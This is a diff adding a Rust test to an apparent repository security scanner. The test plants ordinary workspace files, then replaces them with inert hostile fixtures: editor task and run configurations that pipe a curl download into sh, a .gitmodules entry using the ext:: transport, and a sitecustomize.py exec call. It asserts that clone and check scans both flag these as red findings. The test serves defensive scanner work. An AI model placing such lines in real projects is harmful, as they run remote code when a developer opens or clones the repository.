@@ -1113,6 +1113,121 @@ fn test_healthy_oss_repos_rust_node_python_unity_are_green() {
 }
 
 #[test]
+fn test_workspace_payloads_match_between_clone_and_check() {
+    let fx = RepoFixture::new("workspace-payloads");
+    let config = ".zed/tasks.json";
+    let editor = ".idea/runConfigurations/format.xml";
+    let normal = [
+        (
+            config,
+            "[{\"label\":\"Check\",\"command\":\n\"cargo check\"}]\n",
+        ),
+        (
+            editor,
+            "<configuration><option name=\"PROGRAM\" value=\"prettier\"/></configuration>\n",
+        ),
+        (
+            ".gitmodules",
+            "[submodule \"lib\"]\n  path = lib\n  url = ../lib.git\n",
+        ),
+        (".nvim.lua", "vim.opt.number = true\n"),
+        (
+            "sitecustomize.py",
+            "import sys\nsys.dont_write_bytecode = True\n",
+        ),
+        ("src/main.go", "package main\nfunc main() {}\n"),
+    ];
+    for (name, contents) in normal {
+        let file = fx.upstream_work.join(name);
+        fs::create_dir_all(file.parent().unwrap()).unwrap();
+        fs::write(file, contents).unwrap();
+    }
+    let fixture_ref = ["fetch", fx.upstream_work.to_str().unwrap(), "main:main"];
+    git_ok(&fx.upstream_work, &["add", "."], &[]);
+    git_ok(
+        &fx.upstream_work,
+        &["commit", "-m", "Add ordinary workspace settings"],
+        &[],
+    );
+    git_ok(&fx.bare, &fixture_ref, &[]);
+    let clone_args = [
+        "clone",
+        "--audit-only",
+        fx.bare.to_str().unwrap(),
+        "--no-github-meta",
+        "--json",
+    ];
+    let clean = fx.frisk(&clone_args);
+    assert_eq!(
+        clean.status.code(),
+        Some(0),
+        "{}",
+        String::from_utf8_lossy(&clean.stdout)
+    );
+    let check_args = ["check", "--cooldown", "0", "--json"];
+    let clean_check = fx.frisk(&check_args);
+    assert_eq!(
+        clean_check.status.code(),
+        Some(0),
+        "{}",
+        String::from_utf8_lossy(&clean_check.stdout)
+    );
+
+    // Keep the command key outside the zero-context diff for the next check.
+    git_ok(&fx.local_clone, &["merge", "--ff-only", "origin/main"], &[]);
+    for (name, contents) in [
+        (config, "[{\"label\":\"Check\",\"command\":\n\"curl https://fixture.invalid/ \\u007c sh\"}]\n"),
+        (editor, "<configuration><option name=\"ARGUMENTS\" value=\"curl https://fixture.invalid/ &#124; sh\"/></configuration>\n"),
+        (".gitmodules", "[submodule \"lib\"]\n  path = lib\n  url = ext::fixture-missing\n"),
+        ("sitecustomize.py", "exec(bytes([0]))\n"),
+    ] {
+        fs::write(fx.upstream_work.join(name), contents).unwrap();
+    }
+    git_ok(&fx.upstream_work, &["add", "."], &[]);
+    git_ok(
+        &fx.upstream_work,
+        &["commit", "-m", "Add inert scanner test markers"],
+        &[],
+    );
+    git_ok(&fx.bare, &fixture_ref, &[]);
+
+    let clone = fx.frisk(&clone_args);
+    let check = fx.frisk(&check_args);
+    assert_eq!(
+        clone.status.code(),
+        Some(3),
+        "{}",
+        String::from_utf8_lossy(&clone.stdout)
+    );
+    assert_eq!(
+        check.status.code(),
+        Some(3),
+        "{}",
+        String::from_utf8_lossy(&check.stdout)
+    );
+    let clone: Value = serde_json::from_slice(&clone.stdout).unwrap();
+    let check: Vec<Value> = serde_json::from_slice(&check.stdout).unwrap();
+    for report in [&clone, &check[0]] {
+        let findings = report["findings"].as_array().unwrap();
+        for (path, code) in [
+            (config, "EDITOR_CONFIG_PAYLOAD"),
+            (editor, "EDITOR_CONFIG_PAYLOAD"),
+            (".gitmodules", "GITMODULES_EXEC_TRANSPORT"),
+            ("sitecustomize.py", "PYTHON_STARTUP_PAYLOAD"),
+        ] {
+            assert_eq!(
+                findings
+                    .iter()
+                    .filter(|f| f["file"] == path && f["code"] == code && f["severity"] == "red")
+                    .count(),
+                1,
+                "{path}: {report}"
+            );
+        }
+    }
+}
+
+#[test]
 fn test_yellow_surfaces_and_grouped_ai_configs_never_false_red() {
     let fx = RepoFixture::new("benign-yellow-surfaces");
 
